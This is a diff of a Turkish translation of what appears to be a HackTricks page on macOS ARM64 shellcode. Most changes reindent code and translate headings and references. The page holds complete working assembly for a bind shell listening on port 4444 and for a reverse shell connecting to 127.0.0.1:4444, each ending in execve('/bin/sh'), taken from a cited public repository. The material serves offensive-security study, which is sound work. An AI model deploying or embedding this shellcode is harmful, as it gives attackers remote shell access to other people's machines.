-mov  x2, #16
-mov  x16, #104
-svc  #0x1337
+    /*
+     * bind(s, &sockaddr, 0x10)
+     *
+     * struct sockaddr_in {
+     *     __uint8_t       sin_len;     // sizeof(struct sockaddr_in) = 0x10
+     *     sa_family_t     sin_family;  // AF_INET = 2
+     *     in_port_t       sin_port;    // 4444 = 0x115C
+     *     struct  in_addr sin_addr;    // 0.0.0.0 (4 bytes)
+     *     char            sin_zero[8]; // Don't care
+     * };
+     */
+    mov  x1, #0x0210
+    movk x1, #0x5C11, lsl #16
+    str  x1, [sp, #-8]
+    mov  x2, #8
+    sub  x1, sp, x2
+    mov  x2, #16
+    mov  x16, #104
+    svc  #0x1337
 
 call_listen:
-// listen(s, 2)
-mvn  x0, x3
-lsr  x1, x2, #3
-mov  x16, #106
-svc  #0x1337
+    // listen(s, 2)
+    mvn  x0, x3
+    lsr  x1, x2, #3
+    mov  x16, #106
+    svc  #0x1337
 
 call_accept:
-// c = accept(s, 0, 0)
-mvn  x0, x3
-mov  x1, xzr
-mov  x2, xzr
-mov  x16, #30
-svc  #0x1337
+    // c = accept(s, 0, 0)
+    mvn  x0, x3
+    mov  x1, xzr
+    mov  x2, xzr
+    mov  x16, #30
+    svc  #0x1337
 
-mvn  x3, x0
-lsr  x2, x16, #4
-lsl  x2, x2, #2
+    mvn  x3, x0
+    lsr  x2, x16, #4
+    lsl  x2, x2, #2
 
 call_dup:
-// dup(c, 2) -> dup(c, 1) -> dup(c, 0)
-mvn  x0, x3
-lsr  x2, x2, #1
-mov  x1, x2
-mov  x16, #90
-svc  #0x1337
-mov  x10, xzr
-cmp  x10, x2
-bne  call_dup
+    // dup(c, 2) -> dup(c, 1) -> dup(c, 0)
+    mvn  x0, x3
+    lsr  x2, x2, #1
+    mov  x1, x2
+    mov  x16, #90
+    svc  #0x1337
+    mov  x10, xzr
+    cmp  x10, x2
+    bne  call_dup
 
 call_execve:
-// execve("/bin/sh", 0, 0)
-mov  x1, #0x622F
-movk x1, #0x6E69, lsl #16
-movk x1, #0x732F, lsl #32
-movk x1, #0x68, lsl #48
-str  x1, [sp, #-8]
-mov	 x1, #8
-sub  x0, sp, x1
-mov  x1, xzr
-mov  x2, xzr
-mov  x16, #59
-svc  #0x1337
+    // execve("/bin/sh", 0, 0)
+    mov  x1, #0x622F
+    movk x1, #0x6E69, lsl #16
+    movk x1, #0x732F, lsl #32
+    movk x1, #0x68, lsl #48
+    str  x1, [sp, #-8]
+    mov	 x1, #8
+    sub  x0, sp, x1
+    mov  x1, xzr
+    mov  x2, xzr
+    mov  x16, #59
+    svc  #0x1337
 ```
-#### Reverse shell
 
-[https://github.com/daem0nc0re/macOS_ARM64_Shellcode/blob/master/reverseshell.s](https://github.com/daem0nc0re/macOS_ARM64_Shellcode/blob/master/reverseshell.s) adresinden, **127.0.0.1:4444** adresine revshell<sup>[[3]](#references)</sup> gönderir.
+#### <span class="translation-source-anchor" id="reverse-shell"></span>Ters kabuk
+
+[https://github.com/daem0nc0re/macOS_ARM64_Shellcode/blob/master/reverseshell.s](https://github.com/daem0nc0re/macOS_ARM64_Shellcode/blob/master/reverseshell.s) kaynağından, **127.0.0.1:4444**<sup>[[3]](#references)</sup> adresine ters kabuk
+
 ```armasm
 .section __TEXT,__text
 .global _main
 .align 2
 _main:
 call_socket:
-// s = socket(AF_INET = 2, SOCK_STREAM = 1, 0)
-mov  x16, #97
-lsr  x1, x16, #6
-lsl  x0, x1, #1
-mov  x2, xzr
-svc  #0x1337
+    // s = socket(AF_INET = 2, SOCK_STREAM = 1, 0)
+    mov  x16, #97
+    lsr  x1, x16, #6
+    lsl  x0, x1, #1
+    mov  x2, xzr
+    svc  #0x1337
 
-// save s
-mvn  x3, x0
+    // save s
+    mvn  x3, x0
 
 call_connect:
-/*
-* connect(s, &sockaddr, 0x10)
-*
-* struct sockaddr_in {
-*     __uint8_t       sin_len;     // sizeof(struct sockaddr_in) = 0x10
-*     sa_family_t     sin_family;  // AF_INET = 2
-*     in_port_t       sin_port;    // 4444 = 0x115C
-*     struct  in_addr sin_addr;    // 127.0.0.1 (4 bytes)
-*     char            sin_zero[8]; // Don't care
-* };
-*/
-mov  x1, #0x0210
-movk x1, #0x5C11, lsl #16
-movk x1, #0x007F, lsl #32
-movk x1, #0x0100, lsl #48
-str  x1, [sp, #-8]
-mov  x2, #8
-sub  x1, sp, x2
-mov  x2, #16
-mov  x16, #98
-svc  #0x1337
+    /*
+     * connect(s, &sockaddr, 0x10)
+     *
+     * struct sockaddr_in {
+     *     __uint8_t       sin_len;     // sizeof(struct sockaddr_in) = 0x10
+     *     sa_family_t     sin_family;  // AF_INET = 2
+     *     in_port_t       sin_port;    // 4444 = 0x115C
+     *     struct  in_addr sin_addr;    // 127.0.0.1 (4 bytes)
+     *     char            sin_zero[8]; // Don't care
+     * };
+     */
+    mov  x1, #0x0210
+    movk x1, #0x5C11, lsl #16
+    movk x1, #0x007F, lsl #32
+    movk x1, #0x0100, lsl #48
+    str  x1, [sp, #-8]
+    mov  x2, #8
+    sub  x1, sp, x2
+    mov  x2, #16
+    mov  x16, #98
+    svc  #0x1337
 
-lsr  x2, x2, #2
+    lsr  x2, x2, #2
 
 call_dup:
-// dup(s, 2) -> dup(s, 1) -> dup(s, 0)
-mvn  x0, x3
-lsr  x2, x2, #1
-mov  x1, x2
-mov  x16, #90
-svc  #0x1337
-mov  x10, xzr
-cmp  x10, x2
-bne  call_dup
+    // dup(s, 2) -> dup(s, 1) -> dup(s, 0)
+    mvn  x0, x3
+    lsr  x2, x2, #1
+    mov  x1, x2
+    mov  x16, #90
+    svc  #0x1337
+    mov  x10, xzr
+    cmp  x10, x2
+    bne  call_dup
 
 call_execve:
-// execve("/bin/sh", 0, 0)
-mov  x1, #0x622F
-movk x1, #0x6E69, lsl #16
-movk x1, #0x732F, lsl #32
-movk x1, #0x68, lsl #48
-str  x1, [sp, #-8]
-mov	 x1, #8
-sub  x0, sp, x1
-mov  x1, xzr
-mov  x2, xzr
-mov  x16, #59
-svc  #0x1337
+    // execve("/bin/sh", 0, 0)
+    mov  x1, #0x622F
+    movk x1, #0x6E69, lsl #16
+    movk x1, #0x732F, lsl #32
+    movk x1, #0x68, lsl #48
+    str  x1, [sp, #-8]
+    mov	 x1, #8
+    sub  x0, sp, x1
+    mov  x1, xzr
+    mov  x2, xzr
+    mov  x16, #59
+    svc  #0x1337
 ```
-## Referanslar
+
+## <span class="translation-source-anchor" id="references"></span>Kaynaklar
 
 - [1] [daem0nc0re/macOS_ARM64_Shellcode - shell.s](https://github.com/daem0nc0re/macOS_ARM64_Shellcode/blob/master/shell.s)
 - [2] [daem0nc0re/macOS_ARM64_Shellcode - bindshell.s](https://raw.githubusercontent.com/daem0nc0re/macOS_ARM64_Shellcode/master/bindshell.s)
 - [3] [daem0nc0re/macOS_ARM64_Shellcode - reverseshell.s](https://github.com/daem0nc0re/macOS_ARM64_Shellcode/blob/master/reverseshell.s)
-- [4] [Apple Developer - 712 Objc Msgsend](https://developer.apple.com/documentation/objectivec/1456712-objc_msgsend)
+- [4] [Apple Geliştirici - 712 Objc Mesaj Gönderimi](https://developer.apple.com/documentation/objectivec/1456712-objc_msgsend)
+- [5] [Arm - A profili mimarisi için Arm Mimari Referans Kılavuzu](https://developer.arm.com/documentation/ddi0487/latest)
+- [6] [Apple Platform Security - İşletim sistemi bütünlüğü](https://support.apple.com/guide/security/sec8b776536b/web)
 
 {{#include ../../../banners/hacktricks-training.md}}
